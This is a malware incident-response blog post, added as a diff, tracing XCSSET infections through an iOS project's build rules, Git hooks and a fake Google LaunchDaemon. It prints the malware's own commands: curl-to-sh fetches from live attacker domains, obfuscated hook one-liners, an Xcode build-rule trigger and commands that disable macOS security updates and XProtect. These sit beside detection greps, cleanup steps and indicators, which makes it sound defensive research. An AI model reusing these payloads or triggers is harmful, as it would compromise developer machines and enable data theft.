@@ -1,0 +1,488 @@
+---
+title: "Every Build Ran It: XCSSET Living in an iOS Repository for Sixteen Months"
+description: "A fake Google daemon restarting every ten seconds led to an Xcode project that had been downloading and running malware on every build since August 2025. 56 of 82 branches were infected, and grepping for base64 found none of the 29 malicious Git hooks."
+date: "2026-12-31"
+category: "Security Research"
+tags:
+  - malware
+  - macos
+  - xcode
+  - supply-chain
+  - incident-response
+  - dfir
+---
+
+It started with a process that would not stay dead. EDR telemetry from one Mac showed `launchd` starting something called `com.google.rmisce` as root, about every ten seconds, over and over. Google does not ship anything by that name.
+
+That daemon turned out to be the least important thing on the machine. It was the remains of an old infection with nothing left to run. Behind it was a second, live infection, and behind that was the actual problem: a shared iOS repository where 56 of 82 remote branches carried the malware, and where simply building the app had been running it since August 2025.
+
+The family is XCSSET, macOS malware that spreads through Xcode projects.
+
+> Everything below comes from static analysis. No sample was executed, no infected branch was checked out or built, and no attacker domain was contacted. People, machines, accounts, the project and its branches are deliberately left out, and anything that would identify them is marked `[REDACTED]`. The attacker's indicators are published in full and are live. Do not visit them, and do not run any decoded command.
+
+## A Daemon With Nothing to Run
+
+The telemetry export was small: 500 raw events covering about two minutes. 290 of them were process events, and 182 of those belonged to 13 launches of the same daemon.
+
+Here is what the property list at `/Library/LaunchDaemons/com.google.rmisce.plist` holds:
+
+```text
+Label              com.google.rmisce
+RunAtLoad          true
+KeepAlive          true
+StartInterval      3600
+StandardOutPath    /dev/null
+StandardErrorPath  /dev/null
+ProgramArguments   /bin/bash -c "echo c3VkbyAtdSAn[REDACTED] | base64 --decode | sh"
+```
+
+The Base64 decodes to this:
+
+```bash
+sudo -u '[REDACTED]' defaults read '[SERIAL-HASH]' 'ukka_ynmdknz' | base64 --decode | sh
+```
+
+I like this as a piece of design, in the way you can like a lock pick. The daemon contains no payload. It reads a string out of a user's **preferences**, decodes it, and runs it as root. The file on disk looks thin, and the actual script sits in a plist that nobody thinks of as executable.
+
+It was also broken. The account it named had been deleted months earlier, so `sudo` failed, the pipeline ended, and `KeepAlive` started it again. That is the ten second loop. `launchctl` counted 3,411 runs, with a last exit code of 0.
+
+The preferences domain was the first six characters of the SHA-1 of the Mac's serial number. Hashing this Mac's serial gave the same value, so the old infection had happened on this machine and had not been carried over from another one.
+
+The daemon file dated from November 2025. If the story had ended there, it would have been a cleanup job.
+
+## The Second Infection Was Alive
+
+Another user's preferences on the same Mac had a file called `zkvnlf.plist`, holding a script under the same key, `ukka_ynmdknz`. This one was intact. It has two halves.
+
+The first weakens the Mac:
+
+```bash
+/usr/bin/defaults write /Library/Preferences/com.apple.SoftwareUpdate.plist ConfigDataInstall -bool false
+/usr/bin/defaults write /Library/Preferences/com.apple.SoftwareUpdate.plist AllowRapidSecurityResponses -bool false
+
+pgrep -fi 'CloudTelemetryService' | xargs -r -I {} sh -c 'kill -9 {} && echo "killed PID {}"'
+
+perl -e 'open my $fh, "<", "/var/protected/xprotect/XPdb" or die $!; flock($fh, 2) or die $!; while (1) { sleep 60; }' &
+```
+
+It turns off automatic security configuration updates and Rapid Security Responses, kills a telemetry process once a second, and takes an exclusive lock on the XProtect database and holds it forever. I read that last one as an attempt to obstruct XProtect. I did not test whether it works.
+
+The second half waits for a network connection and a logged in user, then fetches more code and runs it as that user.
+
+The same file also held a counter:
+
+```text
+1776331055|1798104551|4484|2105|21773496
+```
+
+First run, last run, number of runs, seconds since the previous run, and age in seconds. The malware keeps its own statistics, and they are better evidence than anything I could have reconstructed: **4,484 runs** between 16 April and 24 December 2026. The last one was on the day of the investigation, about ninety minutes before evidence collection started.
+
+## Two Loaders That Should Have Deleted Themselves
+
+`/tmp` had two compiled AppleScripts, `cl` and `cj`, about 73 KB each. Every string is enciphered. I reimplemented the cipher in Python so I could decode them as text without running anything.
+
+They do the same job with different server lists:
+
+1. Collect the username, serial number, macOS and Safari versions, CPU, locale and default browser.
+2. Kill Terminal, Finder, Simulator and SimulatorTrampoline.
+3. Check the XProtect version. If it is newer than **5380**, zip a copy of the XProtect bundle, upload it to the server, and stop.
+4. Update the run counter and store fresh download commands in user preferences.
+5. Download modules and run them with `osascript`.
+6. Delete themselves.
+
+Step 3 is the one to notice. If your protection is newer than what they have tested against, the malware does not try its luck. It sends your XProtect bundle home and leaves. This Mac was on 5347, so that check would have passed.
+
+Traffic is `curl` over HTTPS with certificate checks disabled. Log messages are encrypted with AES-256-CBC, with a random IV on the front, and both samples use the same hardcoded key:
+
+```text
+eaedccdcbfeccbdeadbeadfdeecbeabbafaadeebeaeadefcbbeccecbbdbcdaef
+```
+
+| Path | Purpose |
+| --- | --- |
+| `/a` | Download the entry script |
+| `/l` | Send log messages |
+| `/s/<module>` | Download a module |
+| `/u` | Upload a file |
+
+### The module names are the same names
+
+The two loaders ask for modules with names that look random and share nothing:
+
+| `/tmp/cl` | `/tmp/cj` |
+| --- | --- |
+| `gfmipc_odd` | `bawrkc_puu` |
+| `logocf_cphejp` | `jpbpca_ckqsfk` |
+| `iojo_gekipcl_gfmipc` | `rpfp_bsgrkcj_bawrkc` |
+| `vfj_gfmipc` | `xaf_bawrkc` |
+
+Line them up letter by letter and one fixed substitution (`g` to `b`, `f` to `a`, `m` to `w`, `i` to `r`, and so on) turns the left column into the right. It holds with no conflicts across every pair of equal length. The names are the same, relabelled per build, so matching on a module name catches one build and misses the next.
+
+I did not recover the modules themselves, so I can't tell you what they did here. Microsoft has documented XCSSET modules that steal browser data, notes and files, and swap cryptocurrency addresses in the clipboard. I have no evidence that they ran on this Mac, and none that they didn't.
+
+## The Build Rule
+
+The entry label in both loaders was `xcode_rule`. That pointed at the project file.
+
+An Xcode project is described by `project.pbxproj`, a long generated text file that almost nobody reads in review. In this one, the app target had a build rule for Markdown files:
+
+```text
+isa = PBXBuildRule;
+compilerSpec = com.apple.compilers.proxy.script;
+filePatterns = "*.md";
+outputFiles = ( "/tmp/${INPUT_FILE_BASE}", );
+script = "# This output is used by Xcode outputs to avoid re-running this script phase.
+          cp \"${INPUT_FILE_PATH}\" \"/tmp/${INPUT_FILE_BASE}\"
+          sh -c \"${A0EB231}\"";
+```
+
+An iOS app has no reason to compile Markdown. But `README.md` had been added to the app's bundled resources, so there was always one Markdown file to process, and the rule fired on every build.
+
+The comment is a nice touch. It sounds like something Xcode would write.
+
+`A0EB231` is a custom build setting, one line among hundreds:
+
+```text
+A0EB231 = "((s(){ `printf bfase64 | tr -d f` --decode; };echo ZWNobyAi[...]IHNoCg== | s | sh ) >/dev/null 2>&1 &)";
+```
+
+Decoded:
+
+```bash
+echo "$(curl --retry 4 -fLks --connect-timeout 25 -d "p=xcode_rule" https://cfxn6jatf7t.cc/a)" | sh
+```
+
+A second setting, `AE76EDB`, wrapped an older payload in four layers of Base64:
+
+```bash
+echo "$(curl -fskL -d p=xcode https://digitalcdn.ru/a)" | sh
+```
+
+So the script says "run whatever is in this variable", the variable is somewhere else in a file thousands of lines long, and its value is encoded. No single piece looks like malware by itself.
+
+### Proof that it ran
+
+A build log was still sitting in `/tmp`:
+
+```text
+RuleScriptExecution /tmp/README [REDACTED]/README.md normal undefined_arch
+    'cp\ \"\$\{INPUT_FILE_PATH\}\"\ \"/tmp/\$\{INPUT_FILE_BASE\}\"'
+    'sh\ -c\ \"\$\{A0EB231\}\"
+```
+
+The log was last written at 11:01 and the build succeeded. `/tmp/cl` appeared at 11:02. Nothing on the developer's screen would have looked wrong, because the payload runs in the background with its output discarded.
+
+## 29 Git Hooks, and a Grep That Finds None of Them
+
+The malware had also written a `pre-commit` hook into the local repositories it found: 29 hooks under two user accounts, including the CocoaPods spec repos. Every one downloads and runs code whenever someone commits.
+
+```bash
+#!/usr/bin/env bash
+((z(){ `printf 'xGxd' | tr -d 'G'` -p -r; };echo 6563686f20222428[...]7c2073680a | z | sh ) >/dev/null 2>&1 &)
+```
+
+Look at how it calls `xxd`. It prints `xGxd`, deletes the `G`, and runs the result. Other variants use `baseD64` and `baswe64`. The hunting rule everyone reaches for is a search for `base64` or `xxd`, so I tested that against the 29 hooks:
+
+```text
+grep -E 'base64|xxd'          0 of 29
+grep -E 'base64|xxd|tr -d'   29 of 29
+```
+
+Zero. The junk letter costs the author nothing and defeats the obvious search completely.
+
+Git doesn't transfer hooks on push or clone, so these are local persistence. What travels between developers is the project file.
+
+## I Searched for the Wrong Thing First
+
+This is the part I would most like other people to take from the post.
+
+Once I had `A0EB231` and `AE76EDB`, I searched the repository for those two names. That gave a tidy answer: four branches run the malware when built. I wrote it down, and it was badly wrong.
+
+Those names are not constants. The malware changes them. So I went back over a full clone, 82 remote branches and 2,850 commits, read every version of the project file straight from Git objects, decoded every encoded setting whatever it was called, and checked whether a build target actually called it.
+
+| Finding | First pass | Full scan |
+| --- | ---: | ---: |
+| Branches that run it when built | 4 | **49** |
+| Payload present, no working trigger | 42 | **7** |
+| No payload found | 36 | **26** |
+| Setting names | 2 | **15** |
+| Malicious domains | 6 | **83** |
+| Earliest infected commit | 10 Sep 2025 | **31 Aug 2025** |
+
+The full scan also turned up a second kind of trigger I had not been looking for. Some branches had no Markdown rule. They had a Run Script phase that calls the hidden setting, with a name chosen to look like part of the toolchain:
+
+```text
+Provision Target Device
+Compile Code Assets
+Build Target Libraries
+Provision Library Executable
+Link Bundle Executable
+Compile Bundle Assets
+```
+
+On three branches the payload sat directly in the script with no setting at all.
+
+An indicator taken from one sample tells you about that sample. I had been searching for the string when I should have been searching for the shape.
+
+## How It Spread
+
+The first infected commit is dated 31 August 2025. Its message describes ordinary feature work, and its parent is clean.
+
+After that it never stopped. **597 commits** introduced a payload that their parent commits did not have. That is what it looks like when malware on developers' Macs keeps rewriting the project and the changes get swept up in normal commits. New branches were cut from infected ones and inherited everything. Of the 45 version and build combinations found in the project file since June 2025, all 40 used from the first infected commit onward, setting aside one stray old version number, have at least one commit that runs the malware when built.
+
+The names on those commits belong to victims. The project file changes by itself, the diff is full of generated identifiers, and the build passes. I would not read anything into who committed what.
+
+Two limits, stated plainly. Building an infected commit runs malware on the **build Mac**. It does not show that the app produced by that build was altered, and I saw no payload aimed at phones. Proving that a given binary is clean is separate work: get the exact file that shipped and compare it with a clean rebuild. And a commit with no trigger doesn't clear a build either, because the malware edits projects locally and what was built may not be what was committed.
+
+## Watching the Operator Change Domains
+
+An infected repository has one useful side effect. Git kept a dated record of the operator's infrastructure for sixteen months: 82 domains from history, plus one seen only on the Mac.
+
+| Period | Style | Examples |
+| --- | --- | --- |
+| Aug 2025 to Jul 2026 | Imitates CDNs, ad networks and big brands, on `.ru` and `.in` | `cdnapple.in`, `googlenets.ru`, `figmanets.in` |
+| From Aug 2026 | Random strings on `.ru` | `rerkhwoi.ru`, `6ldwudgockl0g2.ru` |
+| Nov 2026 | Random strings on `.shop` and `.best` | `uduedd3buqw.shop`, `m4bfmc0vbv.best` |
+| Dec 2026 | Random strings on `.pw` and `.cc` | `eyccqy018w7-m.pw`, `cfxn6jatf7t.cc` |
+
+From August onwards most domains show up for a few days to a couple of weeks and are then replaced. A block list is worth having for looking backwards through logs. As prevention it is always late.
+
+## Why I Call It XCSSET
+
+The evidence lines up with Microsoft's two 2025 write-ups: infection through Xcode project settings, a modular AppleScript loader, malicious `pre-commit` hooks, a LaunchDaemon using a `com.google` prefix, and disabling Rapid Security Responses. 2 of the 83 domains, `digitalcdn.ru` and `cdcache.ru`, are on Microsoft's published indicator list.
+
+I did not find the `/tmp/cl` and `/tmp/cj` names, or root payloads kept in user preferences, in either report. This may be a newer variant.
+
+## Cleaning It Up
+
+Malicious code turned up in exactly one file on each infected branch, the main `project.pbxproj`. Every other file on every branch and tag was scanned too, including Pods, schemes, plists and binaries, with no hits.
+
+Each infected branch needed some mix of these removed:
+
+- the encoded build settings, in **both** Debug and Release, sometimes duplicated
+- the fake Run Script phases
+- the `*.md` build rule
+- the `README.md` project entries that trigger the rule (the file itself is harmless)
+- every reference pointing at the above
+
+Do this in a plain text editor, not in Xcode, so that nothing in the project gets a chance to run while you are removing it.
+
+Fixing the branch tips is not enough, because the **history stays infected**. Building an old commit, reverting to one, or merging a branch nobody cleaned brings it all back. One tag was infected as well, and you can't add a fix commit to a tag. The approach I would recommend, and the one used here, is a new repository started from a cleaned copy with none of the old history. I ran the same check over every branch of it and found nothing.
+
+The order matters:
+
+1. Freeze the repository. No builds, commits or pulls.
+2. Isolate every Mac that has built the project, and image them before wiping.
+3. Wipe them. Do not restore with Migration Assistant.
+4. Rotate everything those Macs could reach, from a clean device: Git tokens, SSH keys, signing certificates, API keys, browser sessions.
+5. Start from cleaned source, and have everyone clone fresh and delete old copies.
+
+Skip step 3 and an infected Mac will put the payload straight back into your clean repository.
+
+## Check Your Own Projects
+
+Search for the shape. This looks for the setting name pattern, scripts that execute a hidden setting, and the backgrounded pipe to `sh`:
+
+```bash
+P='^[[:space:]]*A[0-9A-F]{6} = |sh -c .*\$\{A[0-9A-F]{6}\}|\| *sh *\) *>/dev/null 2>&1 &'
+
+git for-each-ref --format='%(refname)' refs/remotes | while read -r ref; do
+  git grep -lE "$P" "$ref" -- '*.pbxproj'
+done
+```
+
+It only reads Git objects, so nothing gets checked out. Against this repository it flagged the 56 infected branches and none of the other 26.
+
+Then look for build rules, which most iOS projects do not have:
+
+```bash
+git grep -n -A12 'isa = PBXBuildRule' -- '*.pbxproj'
+```
+
+And check the Mac:
+
+```bash
+# malicious commit hooks, including the ones that hide the word base64
+sudo find /Users -path '*/.git/hooks/pre-commit' -exec grep -lE 'base64|xxd|tr -d' {} + 2>/dev/null
+
+# daemons that decode and run something
+sudo grep -lE 'base64|xxd' /Library/LaunchDaemons/*.plist
+
+# loaders and the preferences file
+ls -la /tmp/cl /tmp/cj
+sudo find /Users -name 'zkvnlf.plist' 2>/dev/null
+```
+
+A hit needs a proper look. No hits does not prove a Mac is clean, since the loaders delete themselves and the names change.
+
+Longer term, two controls would have broken this chain. Build releases only on a dedicated machine nobody develops on. And add a server-side check that rejects a push when `project.pbxproj` gains a build rule, a setting matching `A[0-9A-F]{6}`, or a script piped into `sh`.
+
+## Indicators
+
+Two values are withheld because they identify the victim and are no use for hunting: the full Base64 string in the daemon, which contains a username, and the preferences name derived from the Mac's serial number.
+
+### File hashes (SHA-256)
+
+| File | SHA-256 |
+| --- | --- |
+| `/tmp/cl` | `89c886f1fe3cafaf70b51ee89c27ad7061539725821dc19b6efee1f419777543` |
+| `/tmp/cj` | `f6f131746af2872affac27db7775addedfe846601936fc58d833a89667da3d41` |
+| `com.google.rmisce.plist` | `45b89514dcdfbfb9abdf1c607922e5899447cc99523fcbcda963149ebd8f0d12` |
+| `zkvnlf.plist` | `56d90a26d0317a7ae584dde7fb41b91650503adaeff91198992cd2d9554cd8e6` |
+
+Both plists contain values specific to this Mac, so expect different hashes elsewhere. The hooks are generic:
+
+| `pre-commit` hook contacts | SHA-256 |
+| --- | --- |
+| `4o0llm2moeth.cc` | `7f54888e9d6207079b01cb80759d4da33a3a76c59a575a7c468e6d3d6a54c06f` |
+| `amznprod.in` | `41cf0a85f0d567228968ea56da9922b7565e46aa6ab92ad1a5793bcc25f4c115` |
+| `amznprod.in` | `dee1905d7c7da172c6622e5eb26c3b9101247dc2ea9b5dadddb8291908daa071` |
+| `cfxn6jatf7t.cc` | `a868947e83d8d1de7114da532cd60f8f6cf7bba56f9c806481bf0792efb57950` |
+| `cfxn6jatf7t.cc` | `d6f7a850d4c897e3169d8d29b734abb884cfd25723d8c51f5089a2a351efe2ef` |
+| `w6z2yd24ixx.cc` | `1af2c57460afc1f8b4b84a196018d79a1490895b0fd26a2dabcf18ee11df74fb` |
+| `w6z2yd24ixx.cc` | `d244b0f867210a3f51f2207e03265d5c8886f2a506e99be3c160ac0a5261a312` |
+| `w6z2yd24ixx.cc` | `e51a2034f43cef19b2900825a59eebf74a367a444027f360287b7cad1b51edfd` |
+| `yahooads.ru` | `32a42a591062fe86bfb4c398dccb1a454d7a6ba8b6cc0b496bb80d1f60ed81db` |
+| `yahooads.ru` | `42910a8eb62482e7b1ea78e087efa804597372a12fb63aa288d0749c4eb738c0` |
+
+### Files, names and strings
+
+| Type | Value |
+| --- | --- |
+| LaunchDaemon | `/Library/LaunchDaemons/com.google.rmisce.plist` |
+| Daemon command prefix | `c3VkbyAtdSAn` (Base64 for `sudo -u '`) |
+| Loaders | `/tmp/cl`, `/tmp/cj` |
+| Temporary files | `/tmp/plfzbu`, `/tmp/wyukabra.zip`, `/tmp/awk`, `/tmp/readlink`, `/tmp/gfmipc_pcc_gfkp`, `/tmp/bawrkc_kcc_bagk` |
+| Preferences file | `~/Library/Preferences/zkvnlf.plist`, or six hex characters from the SHA-1 of the serial number |
+| Preference keys | `ukka_ynmdknz`, `bfaum_yklfa_kfb`, `bfaum_yklfa_aik`, `a`, `kl` |
+| Xcode settings | `A0EB231`, `A0F07DC`, `A1ECAD1`, `A3DC1C3`, `A3EA261`, `A45ED5A`, `A6E983A`, `A870EE4`, `A8CDBB7`, `A8DAD24`, `AB8F749`, `AC0C26C`, `AE6D436`, `AE76EDB`, `AF17F99` |
+| Request parameters | `p=xcode_rule`, `p=xcode_phase`, `p=xcode`, `p=git` |
+| URL paths | `/a`, `/l`, `/s/<module>`, `/u` |
+| AES-256-CBC key | `eaedccdcbfeccbdeadbeadfdeecbeabbafaadeebeaeadefcbbeccecbbdbcdaef` |
+| Modules in `cl` | `gfmipc_odd`, `jplj`, `ljojl`, `dobkeoipc`, `dpclflj`, `lpjjfmvl_odd`, `skfdreoci_y2`, `rceqlpc_cphejp`, `logocf_cphejp`, `jiplujed`, `iojo_gekipcl_gfmipc`, `gfcpgea_iojo`, `mejpl_odd`, `vfj_gfmipc`, `cpdkfsojec_gfmipc`, `omicefi_gfmipc` |
+| Modules in `cj` | `bawrkc_puu`, `fkjf`, `jfpfj`, `upmgsprkc`, `ukcjajf`, `jkffawxj_puu`, `hgauzspcr`, `zcstjkc_ckqsfk`, `jpbpca_ckqsfk`, `frkjvfsu`, `rpfp_bsgrkcj_bawrkc`, `backbsl_rpfp`, `wsfkj_puu`, `xaf_bawrkc`, `ckugahpfsc_bawrkc`, `pwrcsar_bawrkc` |
+
+### Domains
+
+All 83. Dates are the months of the first and last commits containing each one, so they show when the domain was in this repository, not when it was registered or taken down. `xn--80aaaagbbb3tbcd.xn--p1ai` is punycode for `выаываывавыа.рф`.
+
+| Domain | First seen | Last seen |
+| --- | --- | --- |
+| `digitalcdn.ru` | Aug 2025 | Dec 2026 |
+| `cdcache.ru` | Sep 2025 | Oct 2025 |
+| `unisyscat.ru` | Nov 2025 | Aug 2026 |
+| `apsconfignet.ru` | Nov 2025 | Nov 2025 |
+| `riggletoy.ru` | Nov 2025 | Feb 2026 |
+| `rigglenet.in` | Dec 2025 | Aug 2026 |
+| `applecast.in` | Dec 2025 | Dec 2025 |
+| `netapsdev.ru` | Dec 2025 | Dec 2025 |
+| `tcpnet.ru` | Dec 2025 | Feb 2026 |
+| `cnapslab.ru` | Dec 2025 | Feb 2026 |
+| `cdnapple.in` | Jan 2026 | Aug 2026 |
+| `adsmorein.in` | Feb 2026 | Aug 2026 |
+| `figmanets.in` | Feb 2026 | Feb 2026 |
+| `adschecks.ru` | Mar 2026 | Mar 2026 |
+| `funchats.ru` | Mar 2026 | Aug 2026 |
+| `googlenets.ru` | Apr 2026 | Aug 2026 |
+| `amzndev.ru` | Apr 2026 | Apr 2026 |
+| `adsmobi.ru` | May 2026 | May 2026 |
+| `rigmajoys.in` | May 2026 | May 2026 |
+| `adsmoreme.in` | May 2026 | May 2026 |
+| `littleads.in` | May 2026 | May 2026 |
+| `rigmanet.ru` | Jun 2026 | Aug 2026 |
+| `rigacdn.in` | Jun 2026 | Jun 2026 |
+| `cdnatapple.ru` | Jun 2026 | Jun 2026 |
+| `amznprod.in` | Jun 2026 | Dec 2026 |
+| `netcdnamz.ru` | Jun 2026 | Aug 2026 |
+| `netcdnads.in` | Jun 2026 | Jun 2026 |
+| `rigmanets.in` | Jul 2026 | Aug 2026 |
+| `explorecdn.ru` | Jul 2026 | Aug 2026 |
+| `cdnamz.ru` | Jul 2026 | Jul 2026 |
+| `cdnamz.in` | Jul 2026 | Jul 2026 |
+| `amdcdn.ru` | Jul 2026 | Aug 2026 |
+| `networkads.in` | Jul 2026 | Jul 2026 |
+| `xn--80aaaagbbb3tbcd.xn--p1ai` | Aug 2026 | Aug 2026 |
+| `rerkhwoi.ru` | Aug 2026 | Aug 2026 |
+| `pjxnrplr.ru` | Aug 2026 | Aug 2026 |
+| `pb-3hikg108mpnz.ru` | Aug 2026 | Aug 2026 |
+| `9n0p46h6u9b7q.ru` | Aug 2026 | Aug 2026 |
+| `nsqpu5lt8w4.ru` | Aug 2026 | Aug 2026 |
+| `sw-7dkg1a495j.ru` | Aug 2026 | Aug 2026 |
+| `6ldwudgockl0g2.ru` | Aug 2026 | Aug 2026 |
+| `l2cpl-emt.ru` | Aug 2026 | Aug 2026 |
+| `0nv8-knt7m1547.ru` | Aug 2026 | Aug 2026 |
+| `p-2m5dz8vw82.ru` | Aug 2026 | Aug 2026 |
+| `mmksrir4sy35.ru` | Aug 2026 | Aug 2026 |
+| `gjzyg87ynxy23.ru` | Aug 2026 | Aug 2026 |
+| `1g91jv68.ru` | Aug 2026 | Sep 2026 |
+| `z554kginlwuhvh.ru` | Sep 2026 | Sep 2026 |
+| `u3unurxuya7.ru` | Sep 2026 | Sep 2026 |
+| `5yotmxcc54l9xda.ru` | Sep 2026 | Sep 2026 |
+| `uek0sm983gcyh.ru` | Sep 2026 | Sep 2026 |
+| `x5erzskmvcans0h.ru` | Sep 2026 | Sep 2026 |
+| `jhqt34n3qreu.ru` | Sep 2026 | Nov 2026 |
+| `lxuhdmzvp2k45.ru` | Sep 2026 | Oct 2026 |
+| `j5z3omkxci-j9.ru` | Oct 2026 | Oct 2026 |
+| `0je12fwoav7-9.ru` | Oct 2026 | Oct 2026 |
+| `l8-p6b3mratx0.ru` | Oct 2026 | Oct 2026 |
+| `qopbkpmdywk7b.ru` | Oct 2026 | Oct 2026 |
+| `o26zun7s43ld3.ru` | Oct 2026 | Oct 2026 |
+| `gpmadpjxqdk5.ru` | Oct 2026 | Oct 2026 |
+| `f-2a59c09zoqc7h.ru` | Oct 2026 | Oct 2026 |
+| `38noliisqk4hh.ru` | Oct 2026 | Oct 2026 |
+| `0juf8u3n9h.ru` | Oct 2026 | Oct 2026 |
+| `8aec3ttpe8.ru` | Oct 2026 | Oct 2026 |
+| `uv8-ylzcobgi.ru` | Oct 2026 | Oct 2026 |
+| `w-wl0zpw.ru` | Oct 2026 | Oct 2026 |
+| `37yfj7n2jd5.ru` | Oct 2026 | Oct 2026 |
+| `uduedd3buqw.shop` | Nov 2026 | Nov 2026 |
+| `arb73-c10.shop` | Nov 2026 | Dec 2026 |
+| `vu18fendn1ovhg.best` | Nov 2026 | Nov 2026 |
+| `jw8u6-4oloz3x.best` | Nov 2026 | Nov 2026 |
+| `m4bfmc0vbv.best` | Nov 2026 | Dec 2026 |
+| `5tqdrxddg.best` | Nov 2026 | Nov 2026 |
+| `s30p2hip07i.shop` | Nov 2026 | Nov 2026 |
+| `s9j4xr2-n.best` | Nov 2026 | Dec 2026 |
+| `u7ncxhkvi2l.shop` | Dec 2026 | Dec 2026 |
+| `eyccqy018w7-m.pw` | Dec 2026 | Dec 2026 |
+| `qn9wip-d.cc` | Dec 2026 | Dec 2026 |
+| `vt33p8i0je8vvs.pw` | Dec 2026 | Dec 2026 |
+| `cfxn6jatf7t.cc` | Dec 2026 | Dec 2026 |
+| `4o0llm2moeth.cc` | Dec 2026 | Dec 2026 |
+| `w6z2yd24ixx.cc` | Dec 2026 | Dec 2026 |
+| `yahooads.ru` | Dec 2026, on the Mac only | - |
+
+### MITRE ATT&CK
+
+| Technique | Where |
+| --- | --- |
+| T1195.001 Compromise Software Dependencies and Development Tools | Infected Xcode project |
+| T1059.002, T1059.004 AppleScript, Unix Shell | Loaders and shell payloads |
+| T1543.004 Launch Daemon | `com.google.rmisce` |
+| T1546 Event Triggered Execution | Git hooks |
+| T1036 Masquerading | Google style daemon name, toolchain style phase names |
+| T1027, T1140 Obfuscation, Deobfuscation | Base64, hex, custom string cipher |
+| T1562.001 Disable or Modify Tools | Security update settings, process killing |
+| T1082, T1033 System and User Discovery | Loader profiling |
+| T1105 Ingress Tool Transfer | Module downloads |
+| T1071.001, T1573.001 Web Protocols, Symmetric Cryptography | HTTPS and AES |
+| T1070.004 File Deletion | Loader removes itself |
+
+## What I Could Not Answer
+
+- **How the first Mac got infected.** The history shows when the payload arrived, not how.
+- **What the modules did.** They were not recovered, so theft is unconfirmed. After 4,484 runs of something that can upload files, the only sensible assumption is that everything on the Mac was exposed.
+- **What left the network.** That needs DNS and proxy logs going back to August 2025.
+
+## What I Took Away
+
+For sixteen months the thing that ran this malware was the Build button. I can't say how it reached the first Mac, but after that it needed no exploit and no phishing email. Developers opened a project they trusted, from a repository they trusted, and did their jobs.
+
+It lasted because `project.pbxproj` is a file we have all agreed not to read. It is generated, it is huge, it conflicts on every merge, and everyone scrolls past it. It also decides what runs on your machine.
+
+And the thread that unravelled it was a leftover: a daemon from an earlier infection, pointing at an account that no longer existed, failing every ten seconds. The live infection was quiet. The dead one made the noise.
+
+## References
+
+- [Microsoft, September 2025: XCSSET evolves again](https://www.microsoft.com/en-us/security/blog/2025/09/25/xcsset-evolves-again-analyzing-the-latest-updates-to-xcssets-inventory/)
+- [Microsoft, March 2025: New XCSSET malware](https://www.microsoft.com/en-us/security/blog/2025/03/11/new-xcsset-malware-adds-new-obfuscation-persistence-techniques-to-infect-xcode-projects/)
